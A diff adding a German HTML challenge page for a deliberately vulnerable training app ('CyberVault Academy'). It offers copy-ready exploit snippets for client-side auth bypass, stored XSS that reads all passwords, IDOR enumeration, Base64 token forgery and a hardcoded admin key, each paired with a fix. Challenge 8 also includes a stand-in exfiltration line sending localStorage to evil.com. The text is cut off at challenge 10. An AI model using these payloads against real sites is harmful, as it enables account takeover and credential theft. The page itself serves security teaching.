@@ -1,0 +1,690 @@
+<!DOCTYPE html>
+<html lang="de">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Security Challenges – CyberVault Academy</title>
+  <link rel="stylesheet" href="/css/style.css">
+  <style>
+    /* ── Code-Snippet mit Copy-Button ── */
+    .snippet {
+      position: relative;
+      background: #000d1a;
+      border: 1px solid rgba(0,212,255,0.18);
+      border-radius: 8px;
+      padding: 12px 14px;
+      margin: 8px 0;
+      font-family: 'Fira Code', 'Courier New', monospace;
+      font-size: 0.82rem;
+      color: #c9d1d9;
+      line-height: 1.7;
+      white-space: pre-wrap;
+      word-break: break-all;
+      padding-right: 90px;
+    }
+    .snippet .copy-btn {
+      position: absolute;
+      top: 8px; right: 8px;
+      padding: 4px 10px;
+      font-size: 0.7rem;
+      font-weight: 700;
+      font-family: inherit;
+      background: rgba(0,212,255,0.12);
+      color: var(--cyan);
+      border: 1px solid rgba(0,212,255,0.3);
+      border-radius: 5px;
+      cursor: pointer;
+      transition: all 0.2s;
+      white-space: nowrap;
+    }
+    .snippet .copy-btn:hover {
+      background: rgba(0,212,255,0.25);
+    }
+    .snippet .copy-btn.copied {
+      background: rgba(0,255,136,0.15);
+      color: var(--green);
+      border-color: rgba(0,255,136,0.4);
+    }
+    .snippet-label {
+      font-size: 0.68rem;
+      font-weight: 700;
+      color: var(--text3);
+      text-transform: uppercase;
+      letter-spacing: 1px;
+      margin-bottom: 4px;
+      margin-top: 10px;
+    }
+    .snippet-label:first-child { margin-top: 0; }
+
+    /* ── Warning box inside hint ── */
+    .hint-warn {
+      display: flex;
+      gap: 8px;
+      align-items: flex-start;
+      padding: 8px 10px;
+      background: rgba(255,136,0,0.08);
+      border: 1px solid rgba(255,136,0,0.25);
+      border-radius: 6px;
+      font-size: 0.8rem;
+      color: var(--orange);
+      margin: 8px 0;
+    }
+    .hint-info {
+      display: flex;
+      gap: 8px;
+      align-items: flex-start;
+      padding: 8px 10px;
+      background: rgba(0,212,255,0.06);
+      border: 1px solid rgba(0,212,255,0.2);
+      border-radius: 6px;
+      font-size: 0.8rem;
+      color: var(--cyan);
+      margin: 8px 0;
+    }
+
+    /* Make challenge-hint visible when open */
+    .challenge-hint {
+      display: none;
+      margin-top: 14px;
+      padding-top: 14px;
+      border-top: 1px solid var(--border);
+    }
+    .challenge-card.open .challenge-hint { display: block; }
+
+    /* ── Technical explanation box ── */
+    .tech-box {
+      margin-top: 16px;
+      padding: 14px 16px;
+      background: rgba(124,58,237,0.06);
+      border: 1px solid rgba(124,58,237,0.22);
+      border-radius: 8px;
+    }
+    .tech-box-title {
+      font-size: 0.75rem;
+      font-weight: 700;
+      color: #a78bfa;
+      text-transform: uppercase;
+      letter-spacing: 1px;
+      margin-bottom: 8px;
+      display: flex;
+      align-items: center;
+      gap: 6px;
+    }
+    .tech-box p {
+      font-size: 0.82rem;
+      color: var(--text2);
+      line-height: 1.65;
+      margin-bottom: 6px;
+    }
+    .tech-box p:last-child { margin-bottom: 0; }
+    .tech-box code {
+      font-family: 'Fira Code', monospace;
+      font-size: 0.78rem;
+      color: var(--cyan);
+      background: rgba(0,212,255,0.08);
+      padding: 1px 5px;
+      border-radius: 3px;
+    }
+    .tech-box strong { color: #e6edf3; }
+
+    /* update counter */
+    #countTotal { color: var(--red); }
+  </style>
+</head>
+<body>
+  <div class="scanline"></div>
+  <canvas id="particles"></canvas>
+
+  <nav class="navbar">
+    <a href="/" class="nav-logo">
+      <svg viewBox="0 0 28 28" fill="none"><path d="M14 2L4 7v8c0 5.55 4.3 10.74 10 12 5.7-1.26 10-6.45 10-12V7L14 2z" fill="rgba(0,212,255,0.15)" stroke="#00d4ff" stroke-width="1.5"/><path d="M10 13.5l2.5 2.5 5-5" stroke="#00d4ff" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/></svg>
+      CyberVault Academy
+    </a>
+    <ul class="nav-links">
+      <li><a href="/">🏠 Home</a></li>
+      <li><a href="/dashboard.html">📊 Dashboard</a></li>
+      <li><a href="/board.html">💬 Board</a></li>
+      <li><a href="/grades.html">📋 Noten</a></li>
+      <li><a href="/challenges.html" class="active">🎯 Challenges</a></li>
+      <li><a href="/admin.html" class="admin-link">🔐 Admin</a></li>
+    </ul>
+    <div class="nav-auth">
+      <span class="nav-user" id="navUser" style="display:none;"></span>
+      <a href="/login.html" class="btn btn-primary btn-sm" id="navLogin">Anmelden</a>
+      <button class="btn btn-ghost btn-sm" id="navLogout" style="display:none" onclick="logout()">Abmelden</button>
+    </div>
+  </nav>
+
+  <!-- Hero -->
+  <section style="position:relative; z-index:1; padding:120px 24px 60px; text-align:center;">
+    <div class="hero-badge">🎯 CTF-Style Lern-Challenges</div>
+    <h1 style="font-family:'Orbitron',monospace; font-size:clamp(2rem,5vw,3.5rem); font-weight:900; margin:16px 0; background:linear-gradient(135deg,#fff,var(--cyan));-webkit-background-clip:text;-webkit-text-fill-color:transparent;background-clip:text;">Security Challenges</h1>
+    <p style="color:var(--text2); max-width:600px; margin:0 auto; line-height:1.6; font-size:1rem;">
+      10 echte Sicherheitslücken warten darauf, von dir entdeckt zu werden.
+      Klicke auf eine Challenge um Erklärung &amp; kopierfertigen Code zu sehen.
+    </p>
+    <div style="margin-top:24px; display:flex; gap:16px; justify-content:center; flex-wrap:wrap;">
+      <div style="text-align:center; padding:16px 24px; background:var(--glass); border:1px solid var(--border); border-radius:10px;">
+        <div style="font-family:'Orbitron',monospace; font-size:1.8rem; font-weight:700;" id="countTotal">10</div>
+        <div style="font-size:0.72rem; color:var(--text2); text-transform:uppercase; margin-top:4px;">Challenges</div>
+      </div>
+      <div style="text-align:center; padding:16px 24px; background:var(--glass); border:1px solid var(--border); border-radius:10px;">
+        <div style="font-family:'Orbitron',monospace; font-size:1.8rem; font-weight:700; color:var(--green);" id="countSolved">0</div>
+        <div style="font-size:0.72rem; color:var(--text2); text-transform:uppercase; margin-top:4px;">Gelöst</div>
+      </div>
+    </div>
+  </section>
+
+  <div style="position:relative; z-index:1; max-width:900px; margin:0 auto; padding:0 24px 80px;">
+
+    <!-- ── C1 ── -->
+    <div class="card challenge-card" id="c1" onclick="toggleChallenge('c1')" style="margin-bottom:12px;">
+      <div class="challenge-number" style="color:var(--red);">01</div>
+      <div style="flex:1;">
+        <div style="display:flex; align-items:center; gap:10px; flex-wrap:wrap; margin-bottom:6px;">
+          <div class="challenge-title">🔐 Admin-Panel entsperren</div>
+          <span class="vuln-badge red">CLIENT-SIDE AUTH</span>
+          <span class="vuln-badge orange">A07:2021</span>
+        </div>
+        <div class="challenge-desc">Das Admin-Panel unter <code style="font-family:'Fira Code',monospace;color:var(--cyan);">/admin.html</code> zeigt einen Sperrbildschirm. Die Prüfung liegt aber nur im Browser. Umgehe den Schutz ohne gültiges Passwort.</div>
+        <div class="challenge-hint">
+          <div class="hint-warn">⚠️ Öffne zuerst <strong>/admin.html</strong>, dann F12 → Konsole → Code eingeben &amp; Enter</div>
+          <div class="snippet-label">Methode 1 — Ein-Zeiler (empfohlen)</div>
+          <div class="snippet" id="s1a">adminUnlock()</div>
+          <div class="snippet-label">Methode 2 — localStorage direkt setzen (kein Reload nötig)</div>
+          <div class="snippet" id="s1b">localStorage.setItem("cva_admin_auth", "true")</div>
+          <div class="snippet-label">Methode 3 — Overlay per DOM entfernen</div>
+          <div class="snippet" id="s1c">document.getElementById("accessDenied").remove()</div>
+          <div class="tech-box">
+            <div class="tech-box-title">⚙️ Wie funktioniert das technisch?</div>
+            <p>Der Server liefert <code>admin.html</code> an <strong>jeden</strong> — ohne Prüfung. Die „Zugangskontrolle" ist reines JavaScript im Browser, das nur <code>localStorage.getItem('cva_admin_auth')</code> liest. Der Wert kann vom Nutzer beliebig gesetzt werden.</p>
+            <p><strong>Schwachstelle:</strong> <em>Client-Side Authentication</em> — Sicherheitsentscheidungen dürfen nie im Browser getroffen werden. Der Server muss bei jedem Request eine gültige Session/JWT prüfen und sonst mit HTTP 401/403 antworten.</p>
+            <p><strong>Richtige Lösung:</strong> Server-seitige Session mit signiertem Cookie (HttpOnly, Secure, SameSite=Strict). Der Server verweigert den Zugriff, bevor HTML überhaupt ausgeliefert wird.</p>
+          </div>
+        </div>
+        <div style="margin-top:10px; display:flex; gap:8px; flex-wrap:wrap;">
+          <a href="/admin.html" class="btn btn-secondary btn-sm" onclick="event.stopPropagation()">Zum Admin Panel →</a>
+          <button class="btn btn-ghost btn-sm" onclick="event.stopPropagation(); markSolved('c1')">✅ Gelöst markieren</button>
+        </div>
+      </div>
+    </div>
+
+    <!-- ── C2 ── -->
+    <div class="card challenge-card" id="c2" onclick="toggleChallenge('c2')" style="margin-bottom:12px;">
+      <div class="challenge-number">02</div>
+      <div style="flex:1;">
+        <div style="display:flex; align-items:center; gap:10px; flex-wrap:wrap; margin-bottom:6px;">
+          <div class="challenge-title">🔑 Klartextpasswörter abrufen</div>
+          <span class="vuln-badge red">SENSITIVE DATA</span>
+          <span class="vuln-badge orange">A02:2021</span>
+        </div>
+        <div class="challenge-desc">Alle Passwörter, IBANs und private Notizen sind ohne Authentifizierung über eine öffentliche API abrufbar.</div>
+        <div class="challenge-hint">
+          <div class="hint-info">💡 Einfach im Browser aufrufen — kein Login nötig</div>
+          <div class="snippet-label">Option A — direkt im Browser öffnen</div>
+          <div class="snippet" id="s2a">http://localhost:3000/data/users.json</div>
+          <div class="snippet-label">Option B — REST-API (gibt count + users zurück)</div>
+          <div class="snippet" id="s2b">http://localhost:3000/api/users</div>
+          <div class="snippet-label">Option C — alle E-Mails + Passwörter in der Konsole (F12)</div>
+          <div class="snippet" id="s2c">fetch("/api/users").then(r => r.json()).then(d => d.users.forEach(u => console.log(u.email, "→", u.password)))</div>
+          <div class="tech-box">
+            <div class="tech-box-title">⚙️ Wie funktioniert das technisch?</div>
+            <p>Der Express-Server hat <code>app.use('/data', express.static('data'))</code> — damit wird der gesamte <code>data/</code>-Ordner als statisches Verzeichnis im Web verfügbar. <code>users.json</code> ist dort abgelegt und kann direkt aufgerufen werden.</p>
+            <p>Zusätzlich liefert <code>GET /api/users</code> alle Nutzerdaten ohne jede Authentifizierungsprüfung zurück. Im Code fehlt schlicht ein <code>if(!isAdmin) return res.status(401)...</code>.</p>
+            <p><strong>Richtige Lösung:</strong> Nie den Datenbankordner als Static-Middleware exponieren. API-Endpunkte mit Auth-Middleware schützen. Passwörter mit <strong>bcrypt</strong> (Work-Factor ≥ 12) hashen — niemals Klartext speichern.</p>
+          </div>
+        </div>
+        <div style="margin-top:10px; display:flex; gap:8px; flex-wrap:wrap;">
+          <a href="/api/users" target="_blank" class="btn btn-danger btn-sm" onclick="event.stopPropagation()">⚠️ /api/users öffnen</a>
+          <button class="btn btn-ghost btn-sm" onclick="event.stopPropagation(); markSolved('c2')">✅ Gelöst markieren</button>
+        </div>
+      </div>
+    </div>
+
+    <!-- ── C3 ── -->
+    <div class="card challenge-card" id="c3" onclick="toggleChallenge('c3')" style="margin-bottom:12px;">
+      <div class="challenge-number">03</div>
+      <div style="flex:1;">
+        <div style="display:flex; align-items:center; gap:10px; flex-wrap:wrap; margin-bottom:6px;">
+          <div class="challenge-title">💉 XSS-Angriff ausführen</div>
+          <span class="vuln-badge red">XSS</span>
+          <span class="vuln-badge orange">A03:2021</span>
+        </div>
+        <div class="challenge-desc">Das Community Board rendert Nachrichten direkt als HTML ohne Bereinigung. Führe eigenen JavaScript-Code im Browser aus.</div>
+        <div class="challenge-hint">
+          <div class="hint-warn">⚠️ Payload auf dem Board <strong>als Nachricht</strong> absenden — nicht in die Konsole eingeben!</div>
+          <div class="snippet-label">Payload 1 — einfacher Alert-Test</div>
+          <div class="snippet" id="s3a">&lt;img src=x onerror="alert('XSS!')"&gt;</div>
+          <div class="snippet-label">Payload 2 — Admin-Passwort per alert anzeigen (Index 0 = Admin)</div>
+          <div class="snippet" id="s3b">&lt;img src=x onerror="fetch('/api/users').then(r=&gt;r.json()).then(d=&gt;alert(d.users[0].password))"&gt;</div>
+          <div class="snippet-label">Payload 3 — alle Passwörter in die Konsole schreiben (kein alert nötig)</div>
+          <div class="snippet" id="s3c">&lt;img src=x onerror="fetch('/api/users').then(r=&gt;r.json()).then(d=&gt;d.users.forEach(u=&gt;console.log(u.email,u.password)))"&gt;</div>
+          <div class="hint-info">💡 Falls Chrome alerts blockiert: Seite neu laden oder Payload 3 verwenden (Ergebnis in F12 → Konsole)</div>
+          <div class="tech-box">
+            <div class="tech-box-title">⚙️ Wie funktioniert das technisch?</div>
+            <p>Das Board rendert empfangene Nachrichten direkt mit <code>div.innerHTML = message</code>. Der Browser parst dabei auch <code>&lt;img&gt;</code>-, <code>&lt;script&gt;</code>- und andere Tags mitsamt Event-Handlern wie <code>onerror</code>. Ein <code>&lt;img src=x&gt;</code> schlägt fehl (kein Bild namens „x"), woraufhin der Browser <code>onerror</code> ausführt — in dem wir beliebigen JS-Code einschleusen.</p>
+            <p><strong>Stored XSS</strong> ist besonders gefährlich: Der Payload wird in der Datenbank gespeichert und bei jedem Seitenaufruf für alle Nutzer ausgeführt — inkl. Admins.</p>
+            <p><strong>Richtige Lösung:</strong> Eingaben mit einer Bibliothek wie <strong>DOMPurify</strong> sanitisieren oder <code>textContent</code> statt <code>innerHTML</code> verwenden. Dazu eine strikte <strong>Content-Security-Policy</strong> setzen, die Inline-Scripts verbietet.</p>
+          </div>
+        </div>
+        <div style="margin-top:10px; display:flex; gap:8px; flex-wrap:wrap;">
+          <a href="/board.html" class="btn btn-secondary btn-sm" onclick="event.stopPropagation()">Zum Board →</a>
+          <button class="btn btn-ghost btn-sm" onclick="event.stopPropagation(); markSolved('c3')">✅ Gelöst markieren</button>
+        </div>
+      </div>
+    </div>
+
+    <!-- ── C4 ── -->
+    <div class="card challenge-card" id="c4" onclick="toggleChallenge('c4')" style="margin-bottom:12px;">
+      <div class="challenge-number">04</div>
+      <div style="flex:1;">
+        <div style="display:flex; align-items:center; gap:10px; flex-wrap:wrap; margin-bottom:6px;">
+          <div class="challenge-title">👁️ Fremde Noten einsehen (IDOR)</div>
+          <span class="vuln-badge orange">IDOR</span>
+          <span class="vuln-badge orange">A01:2021</span>
+        </div>
+        <div class="challenge-desc">Die Noten-API prüft keine Berechtigung. Durch Änderung der ID-Parameter lassen sich alle Datensätze einsehen.</div>
+        <div class="challenge-hint">
+          <div class="hint-info">💡 Einfach im Browser aufrufen — IDs 1–5 sind gültig</div>
+          <div class="snippet-label">Annas Noten (ID 3)</div>
+          <div class="snippet" id="s4a">http://localhost:3000/api/grades?id=3</div>
+          <div class="snippet-label">Admin-Profil mit IBAN (ID 1)</div>
+          <div class="snippet" id="s4b">http://localhost:3000/api/profile/1</div>
+          <div class="snippet-label">Alle Profile auf einmal in der Konsole (F12)</div>
+          <div class="snippet" id="s4c">for(let i=1;i<=5;i++){fetch("/api/profile/"+i).then(r=>r.json()).then(d=>console.log(d.name,"→",d.iban,d.password))}</div>
+          <div class="tech-box">
+            <div class="tech-box-title">⚙️ Wie funktioniert das technisch?</div>
+            <p><strong>IDOR (Insecure Direct Object Reference)</strong>: Der Server nimmt den Parameter <code>?id=X</code> oder <code>/profile/:id</code> direkt aus der URL und gibt das zugehörige Objekt zurück — ohne zu prüfen, ob der anfragende Nutzer berechtigt ist, diesen Datensatz zu sehen.</p>
+            <p>Im Code steht sinngemäß: <code>const user = users.find(u => u.id === id); res.json(user);</code> — keinerlei Prüfung ob <code>req.session.userId === id</code>.</p>
+            <p><strong>Richtige Lösung:</strong> Nach der Authentifizierung die angeforderte ID mit der Session-ID vergleichen. Für Admin-Zugriff auf Fremddaten zusätzlich eine Rollen-Prüfung einbauen (<em>Principle of Least Privilege</em>).</p>
+          </div>
+        </div>
+        <div style="margin-top:10px; display:flex; gap:8px; flex-wrap:wrap;">
+          <a href="/grades.html" class="btn btn-secondary btn-sm" onclick="event.stopPropagation()">Zur Notenübersicht →</a>
+          <button class="btn btn-ghost btn-sm" onclick="event.stopPropagation(); markSolved('c4')">✅ Gelöst markieren</button>
+        </div>
+      </div>
+    </div>
+
+    <!-- ── C5 ── -->
+    <div class="card challenge-card" id="c5" onclick="toggleChallenge('c5')" style="margin-bottom:12px;">
+      <div class="challenge-number">05</div>
+      <div style="flex:1;">
+        <div style="display:flex; align-items:center; gap:10px; flex-wrap:wrap; margin-bottom:6px;">
+          <div class="challenge-title">🔓 Auth-Token dekodieren &amp; fälschen</div>
+          <span class="vuln-badge red">BROKEN AUTH</span>
+          <span class="vuln-badge orange">A07:2021</span>
+        </div>
+        <div class="challenge-desc">Nach dem Login gibt der Server einen „Sicherheits-Token" aus — der jedoch nur Base64-kodiert ist. Dekodiere ihn und fälsche einen Admin-Token.</div>
+        <div class="challenge-hint">
+          <div class="hint-warn">⚠️ Schritt 1: Erst einloggen! Sonst ist der Token null und atob() schlägt fehl.<br>Login: <strong>max@student.cybervault.io</strong> / <strong>passwort123</strong></div>
+          <div class="snippet-label">Schritt 2 — Token aus localStorage lesen (Konsole, F12)</div>
+          <div class="snippet" id="s5a">localStorage.getItem("cva_token")</div>
+          <div class="snippet-label">Schritt 3 — Token dekodieren → zeigt userId:email:rolle:timestamp im Klartext</div>
+          <div class="snippet" id="s5b">atob(localStorage.getItem("cva_token"))</div>
+          <div class="snippet-label">Schritt 4 — Admin-Token fälschen (Base64 ist keine Verschlüsselung!)</div>
+          <div class="snippet" id="s5c">btoa("1:admin@cybervault.io:admin:" + Date.now())</div>
+          <div class="snippet-label">Schritt 5 — gefälschten Token im localStorage setzen</div>
+          <div class="snippet" id="s5d">localStorage.setItem("cva_token", btoa("1:admin@cybervault.io:admin:" + Date.now()))</div>
+          <div class="hint-info">💡 Fazit: Base64 ≠ Verschlüsselung. Sichere Tokens verwenden JWT mit HMAC-SHA256-Signatur.</div>
+          <div class="tech-box">
+            <div class="tech-box-title">⚙️ Wie funktioniert das technisch?</div>
+            <p><strong>Base64</strong> ist eine Kodierung, keine Verschlüsselung. Jeder kann <code>atob()</code> aufrufen und den Inhalt im Klartext lesen. Der CyberVault-Token kodiert <code>userId:email:role:timestamp</code> — all diese Felder kann ein Angreifer selbst zusammenbauen und neu kodieren.</p>
+            <p><strong>JWT (JSON Web Token)</strong> löst das Problem mit einer kryptographischen Signatur: <code>Header.Payload.Signature</code>. Die Signatur wird mit <strong>HMAC-SHA256</strong> und einem geheimen Server-Schlüssel erzeugt. Ohne diesen Schlüssel kann ein gefälschtes Token nicht korrekt signiert werden — der Server lehnt es ab.</p>
+            <p><strong>Richtige Lösung:</strong> <code>jsonwebtoken</code> auf dem Server, Secret nur dort bekannt, Token auf Signatur prüfen bei jedem Request. Kurze Ablaufzeit (15 min) + Refresh-Token-Rotation.</p>
+          </div>
+        </div>
+        <div style="margin-top:10px; display:flex; gap:8px; flex-wrap:wrap;">
+          <a href="/login.html" class="btn btn-secondary btn-sm" onclick="event.stopPropagation()">Zum Login →</a>
+          <button class="btn btn-ghost btn-sm" onclick="event.stopPropagation(); markSolved('c5')">✅ Gelöst markieren</button>
+        </div>
+      </div>
+    </div>
+
+    <!-- ── C6 ── -->
+    <div class="card challenge-card" id="c6" onclick="toggleChallenge('c6')" style="margin-bottom:12px;">
+      <div class="challenge-number">06</div>
+      <div style="flex:1;">
+        <div style="display:flex; align-items:center; gap:10px; flex-wrap:wrap; margin-bottom:6px;">
+          <div class="challenge-title">📄 Secrets im Quellcode finden</div>
+          <span class="vuln-badge orange">INFO DISCLOSURE</span>
+          <span class="vuln-badge orange">A05:2021</span>
+        </div>
+        <div class="challenge-desc">Entwickler hinterlassen oft sensible Informationen als Kommentare im HTML-Quellcode. Finde die versteckten Credentials und API-Keys.</div>
+        <div class="challenge-hint">
+          <div class="hint-info">💡 Rechtsklick auf die Seite → „Seitenquelltext anzeigen" (oder Strg+U)</div>
+          <div class="snippet-label">Diese drei Seiten enthalten versteckte Secrets</div>
+          <div class="snippet" id="s6a">http://localhost:3000/index.html      → Suche nach: &lt;!-- TODO
+http://localhost:3000/login.html     → Suche nach: Testaccounts
+http://localhost:3000/admin.html     → Suche nach: API Admin-Key</div>
+          <div class="tech-box">
+            <div class="tech-box-title">⚙️ Wie funktioniert das technisch?</div>
+            <p>HTML-Kommentare (<code>&lt;!-- ... --&gt;</code>) sind im Browser unsichtbar, aber im Quellcode (<kbd>Strg+U</kbd>) für jeden lesbar. Entwickler lassen oft temporäre Notizen, Test-Credentials oder API-Keys als Kommentare stehen — und vergessen sie zu entfernen.</p>
+            <p>Gleiches gilt für JavaScript-Dateien: hartcodierte Secrets, Debug-Ausgaben (<code>console.log(apiKey)</code>) oder auskommentierter Code mit sensiblen Infos werden bei jedem Seitenaufruf an den Browser übertragen.</p>
+            <p><strong>Richtige Lösung:</strong> Secrets gehören in <strong>Umgebungsvariablen</strong> (<code>process.env.SECRET</code>), nicht in den Code. Vor dem Deployment automatisierte Scans mit Tools wie <strong>truffleHog</strong> oder <strong>git-secrets</strong> einsetzen.</p>
+          </div>
+        </div>
+        <div style="margin-top:10px;">
+          <button class="btn btn-ghost btn-sm" onclick="event.stopPropagation(); markSolved('c6')">✅ Gelöst markieren</button>
+        </div>
+      </div>
+    </div>
+
+    <!-- ── C7 ── -->
+    <div class="card challenge-card" id="c7" onclick="toggleChallenge('c7')" style="margin-bottom:12px;">
+      <div class="challenge-number">07</div>
+      <div style="flex:1;">
+        <div style="display:flex; align-items:center; gap:10px; flex-wrap:wrap; margin-bottom:6px;">
+          <div class="challenge-title">🌐 Versteckten Admin-API-Endpunkt aufrufen</div>
+          <span class="vuln-badge orange">CORS / BROKEN AUTH</span>
+          <span class="vuln-badge orange">A05:2021</span>
+        </div>
+        <div class="challenge-desc">Ein Admin-Endpunkt ist nur durch einen HTTP-Header „geschützt" — den man im Quellcode findet. Der Server gibt daraufhin alle Nutzerdaten, Nachrichten und Serverinfos zurück.</div>
+        <div class="challenge-hint">
+          <div class="hint-warn">⚠️ In die Konsole eingeben (F12 → Console) — nicht als Board-Nachricht!</div>
+          <div class="snippet-label">Admin-Stats abrufen — zeigt alle Nutzerdaten + Serverinfos in der Konsole</div>
+          <div class="snippet" id="s7a">fetch("/api/admin/stats", {
+  headers: { "X-Admin-Key": "CVA-ADMIN-2024" }
+}).then(r => r.json()).then(d => console.log(d))</div>
+          <div class="snippet-label">Nur die Passwörter ausgeben</div>
+          <div class="snippet" id="s7b">fetch("/api/admin/stats", {
+  headers: { "X-Admin-Key": "CVA-ADMIN-2024" }
+}).then(r => r.json()).then(d => d.users.forEach(u => console.log(u.email, u.password)))</div>
+          <div class="snippet-label">Response-Header anschauen (zeigt CORS: * und Debug-Infos)</div>
+          <div class="snippet" id="s7c">fetch("/api/admin/stats", {
+  headers: { "X-Admin-Key": "CVA-ADMIN-2024" }
+}).then(r => { r.headers.forEach((v,k) => console.log(k, ":", v)); return r.json() }).then(d => console.log("Env:", d.env))</div>
+          <div class="hint-info">💡 Die Antwort enthält auch process.env — alle Umgebungsvariablen des Servers!</div>
+          <div class="tech-box">
+            <div class="tech-box-title">⚙️ Wie funktioniert das technisch?</div>
+            <p><strong>CORS (Cross-Origin Resource Sharing)</strong>: Normalerweise blockiert der Browser Requests an fremde Domains. Mit <code>Access-Control-Allow-Origin: *</code> hebt der Server diese Beschränkung auf — jede Website kann API-Requests stellen.</p>
+            <p>Der „Schutz" durch <code>X-Admin-Key: CVA-ADMIN-2024</code> ist ein statisches Secret im Quellcode — gefunden in Challenge 6. HTTP-Header können von jedem gesetzt werden: <code>fetch(url, { headers: { "X-Admin-Key": "..." } })</code>.</p>
+            <p><strong>Richtige Lösung:</strong> CORS auf erlaubte Origins einschränken (<code>origin: 'https://meinedomain.de'</code>). Admin-Endpunkte hinter echter Session-Authentifizierung schützen — kein statischer API-Key im Quellcode.</p>
+          </div>
+        </div>
+        <div style="margin-top:10px;">
+          <button class="btn btn-ghost btn-sm" onclick="event.stopPropagation(); markSolved('c7')">✅ Gelöst markieren</button>
+        </div>
+      </div>
+    </div>
+
+    <!-- ── C8 ── -->
+    <div class="card challenge-card" id="c8" onclick="toggleChallenge('c8')" style="margin-bottom:12px;">
+      <div class="challenge-number">08</div>
+      <div style="flex:1;">
+        <div style="display:flex; align-items:center; gap:10px; flex-wrap:wrap; margin-bottom:6px;">
+          <div class="challenge-title">💾 Passwort im localStorage finden</div>
+          <span class="vuln-badge orange">INSECURE STORAGE</span>
+          <span class="vuln-badge orange">A02:2021</span>
+        </div>
+        <div class="challenge-desc">Nach dem Login werden das komplette Nutzerobjekt (inkl. Passwort!) und der Token unverschlüsselt im localStorage gespeichert.</div>
+        <div class="challenge-hint">
+          <div class="hint-warn">⚠️ Erst einloggen! Dann F12 → Console → Code eingeben.<br>Login: <strong>max@student.cybervault.io</strong> / <strong>passwort123</strong></div>
+          <div class="snippet-label">Schritt 1 — Eigene Nutzerdaten inkl. Passwort lesen</div>
+          <div class="snippet" id="s8a">JSON.parse(localStorage.getItem("cva_user"))</div>
+          <div class="snippet-label">Schritt 2 — Alle gespeicherten Keys + Werte anzeigen</div>
+          <div class="snippet" id="s8b">Object.keys(localStorage).forEach(k => console.log(k, "→", localStorage.getItem(k)))</div>
+          <div class="snippet-label">Schritt 3 — Passwort direkt auslesen</div>
+          <div class="snippet" id="s8c">JSON.parse(localStorage.getItem("cva_user")).password</div>
+          <div class="hint-info">💡 Jedes Script auf der Seite (auch XSS-injizierter Code!) kann auf localStorage zugreifen. HttpOnly-Cookies wären sicher.</div>
+          <div class="tech-box">
+            <div class="tech-box-title">⚙️ Wie funktioniert das technisch?</div>
+            <p><strong>localStorage</strong> ist eine Browser-Datenbank, die für alle JavaScript-Code auf der gleichen Origin zugänglich ist — also auch für XSS-Payloads. Nach dem Login speichert CyberVault das komplette Nutzerobjekt inklusive Passwort darin.</p>
+            <p>Ein XSS-Angriff aus Challenge 3 könnte direkt darauf zugreifen: <code>fetch('https://evil.com?p=' + localStorage.getItem('cva_user'))</code> — alle Daten fliegen zum Angreifer-Server.</p>
+            <p><strong>Richtige Lösung:</strong> Session-Tokens in <strong>HttpOnly-Cookies</strong> speichern — JavaScript kann darauf nicht zugreifen. Passwörter dürfen nie im Client gespeichert werden. Minimale Daten im Token (nur User-ID), sensible Daten immer server-seitig halten.</p>
+          </div>
+        </div>
+        <div style="margin-top:10px; display:flex; gap:8px; flex-wrap:wrap;">
+          <a href="/login.html" class="btn btn-secondary btn-sm" onclick="event.stopPropagation()">Zum Login →</a>
+          <button class="btn btn-ghost btn-sm" onclick="event.stopPropagation(); markSolved('c8')">✅ Gelöst markieren</button>
+        </div>
+      </div>
+    </div>
+
+    <!-- ── C9 ── -->
+    <div class="card challenge-card" id="c9" onclick="toggleChallenge('c9')" style="margin-bottom:12px;">
+      <div class="challenge-number">09</div>
+      <div style="flex:1;">
+        <div style="display:flex; align-items:center; gap:10px; flex-wrap:wrap; margin-bottom:6px;">
+          <div class="challenge-title">⚠️ Stack-Trace aus Fehler-Response lesen</div>
+          <span class="vuln-badge orange">INFO DISCLOSURE</span>
+          <span class="vuln-badge orange">A05:2021</span>
+        </div>
+        <div class="challenge-desc">Fehlerhafte API-Anfragen geben interne Node.js-Stack-Traces und Datenbankstruktur preis.</div>
+        <div class="challenge-hint">
+          <div class="hint-info">💡 Einfach im Browser aufrufen — der Fehler ist sichtbar als JSON</div>
+          <div class="snippet-label">Fehler provozieren — gibt Stack-Trace zurück</div>
+          <div class="snippet" id="s9a">http://localhost:3000/api/profile/999</div>
+          <div class="snippet-label">Oder in der Konsole, um den vollen Inhalt zu sehen</div>
+          <div class="snippet" id="s9b">fetch("/api/profile/999").then(r => r.json()).then(d => { console.log("Stack:", d.stack); console.log("DB Query:", d.hint) })</div>
+          <div class="tech-box">
+            <div class="tech-box-title">⚙️ Wie funktioniert das technisch?</div>
+            <p>In Node.js/Express gibt es bei einem Fehler ein <code>Error</code>-Objekt mit einem <code>.stack</code>-Property — einer mehrzeiligen Zeichenkette, die den kompletten Aufruf-Pfad bis zum Fehler zeigt: Dateinamen, Zeilennummern, interne Module.</p>
+            <p>CyberVault gibt diesen Stack direkt in der JSON-Antwort zurück: <code>res.json({ error: e.message, stack: e.stack, hint: dbQuery })</code>. Ein Angreifer erfährt damit z. B. den Server-Pfad, verwendete Libraries mit Versionen und die Struktur interner Datenbankabfragen — wertvolle Informationen für weitere Angriffe.</p>
+            <p><strong>Richtige Lösung:</strong> Im Production-Modus (<code>NODE_ENV=production</code>) nur generische Fehlermeldungen zurückgeben. Stack-Traces nur intern loggen (Server-Logs, Sentry, etc.) — niemals an den Client senden.</p>
+          </div>
+        </div>
+        <div style="margin-top:10px; display:flex; gap:8px; flex-wrap:wrap;">
+          <a href="/api/profile/999" target="_blank" class="btn btn-secondary btn-sm" onclick="event.stopPropagation()">Fehler auslösen →</a>
+          <button class="btn btn-ghost btn-sm" onclick="event.stopPropagation(); markSolved('c9')">✅ Gelöst markieren</button>
+        </div>
+      </div>
+    </div>
+
+    <!-- ── C10 NEU: Brute Force ── -->
+    <div class="card challenge-card" id="c10" onclick="toggleChallenge('c10')" style="margin-bottom:12px; border-color:rgba(124,58,237,0.3);">
+      <div class="challenge-number" style="color:var(--purple);">10</div>
+      <div style="flex:1;">
+        <div style="display:flex; align-items:center; gap:10px; flex-wrap:wrap; margin-bottom:6px;">
+          <div class="challenge-title">🔨 Passwort per Brute-Force knacken</div>
+          <span class="vuln-badge" style="background:rgba(124,58,237,0.15);color:#a78bfa;border-color:rgba(124,58,237,0.3);">NO RATE LIMIT</span>
+          <span class="vuln-badge orange">A07:2021</span>
+          <span class="vuln-badge green">NEU</span>
+        </div>
+        <div class="challenge-desc">
